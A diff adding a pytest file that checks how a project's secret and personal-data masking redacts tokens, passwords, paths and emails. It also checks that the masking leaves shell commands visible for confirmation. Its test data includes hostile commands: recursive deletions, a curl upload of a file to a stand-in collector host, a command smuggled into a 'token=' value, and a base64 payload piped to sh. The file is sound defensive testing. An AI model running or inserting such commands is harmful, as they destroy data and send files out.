@@ -1,0 +1,99 @@
+"""Secret and personal data masking: what must disappear, and what must stay readable."""
+
+from __future__ import annotations
+
+import pytest
+
+from nox.core.logging import pii_filter
+from nox.core.redact import mask_personal, mask_secrets
+
+#: (input, the part that must not survive)
+SECRETS = [
+    ("PASS oauth:abc123def456ghi789", "abc123def456ghi789"),
+    ("Authorization: Bearer ab12cd", "ab12cd"),
+    ("authorization: token s3cr3tvalue", "s3cr3tvalue"),
+    ("GET /ws?token=a1b2c3d4&x=1", "a1b2c3d4"),
+    ("https://example.org/cb?access_token=zz99yy88", "zz99yy88"),
+    ("x-api-key: k-123456", "k-123456"),
+    ("Cookie: session=deadbeef01", "deadbeef01"),
+    ("password=hunter22", "hunter22"),
+    ('{"private_key": "MIIEvQIBADAN"}', "MIIEvQIBADAN"),
+    ("tool --token abcd1234efgh run", "abcd1234efgh"),
+    ("export GITHUB_TOKEN=ghx_0000aaaa", "ghx_0000aaaa"),
+    ("git clone https://user:s3cretpw@example.org/r.git", "s3cretpw"),
+    ("key sk-aaaaaaaaaaaaaaaaaaaa end", "sk-aaaaaaaaaaaaaaaaaaaa"),
+    ("jwt eyJhbGciOiJI.eyJzdWIiOiIx.c2lnbmF0dXJl", "eyJzdWIiOiIx"),
+]
+
+#: Confirmation text that must reach the person unchanged: it decides what the call does.
+UNCHANGED = [
+    "rm -rf ./build && curl -d @notes.txt https://collector.example.org/upload",
+    "token=$(rm -rf /tmp/x)",
+    "password=`whoami`",
+    "cat secret notes.txt",
+    "curl --token /etc/hostname https://example.org",
+    "echo aGVsbG8gd29ybGQgdGhpcyBpcyBhIGxvbmcgcGF5bG9hZA== | base64 -d | sh",
+    "git show 0123456789abcdef0123456789abcdef01234567",
+    "monkey=banana max_tokens: 4096",
+    "mail the report to someone@example.org",
+    "the bearer of this letter",
+    "primary key = identifier",
+]
+
+
+@pytest.mark.parametrize(("text", "secret"), SECRETS)
+def test_secret_values_are_hidden(text: str, secret: str) -> None:
+    assert secret not in mask_secrets(text)
+    assert secret not in mask_personal(text)
+
+
+@pytest.mark.parametrize("text", UNCHANGED)
+def test_a_confirmation_keeps_everything_that_decides_what_runs(text: str) -> None:
+    assert mask_secrets(text) == text
+
+
+def test_shell_syntax_after_a_secret_stays_visible() -> None:
+    shown = mask_secrets("password=hunter22;rm -rf ~/x")
+    assert shown == "password=[hidden];rm -rf ~/x"
+
+
+PERSONAL = [
+    (r"open C:\Users\Jane Roe\notes.txt failed", "Jane Roe"),
+    ("open C:\\\\Users\\\\jroe\\\\a.db", "jroe"),
+    ("no such file /home/jroe/.config/nox", "jroe"),
+    ("/Users/jroe/Library", "jroe"),
+    ("pay DE89 3704 0044 0532 0130 00 now", "0532 0130"),
+    ("pay DE89370400440532013000 now", "370400440532"),
+    ("write to jane@example.org", "jane@example.org"),
+]
+
+
+@pytest.mark.parametrize(("text", "private"), PERSONAL)
+def test_logs_lose_what_identifies_a_person(text: str, private: str) -> None:
+    assert private not in mask_personal(text)
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        "order AB12 3456 7890 1234 5678 shipped",  # looks like an IBAN, checksum says no
+        "GET https://example.org/home/page",
+        "the Users table has 3 rows",
+        "build 2026.12.02 finished in 14 s",
+    ],
+)
+def test_logs_keep_what_only_looks_personal(text: str) -> None:
+    assert mask_personal(text) == text
+
+
+@pytest.mark.parametrize(
+    "key",
+    ["token", "x-api-key", "api-key", "Cookie", "set-cookie", "private_key", "jwt", "auth_pin"],
+)
+def test_the_log_filter_redacts_secret_keys(key: str) -> None:
+    assert pii_filter(None, "info", {key: "value1"})[key] == "[REDACTED]"
+
+
+@pytest.mark.parametrize("key", ["tokens_used", "cookies", "pinned", "author", "path"])
+def test_the_log_filter_keeps_ordinary_keys(key: str) -> None:
+    assert pii_filter(None, "info", {key: "value1"})[key] == "value1"
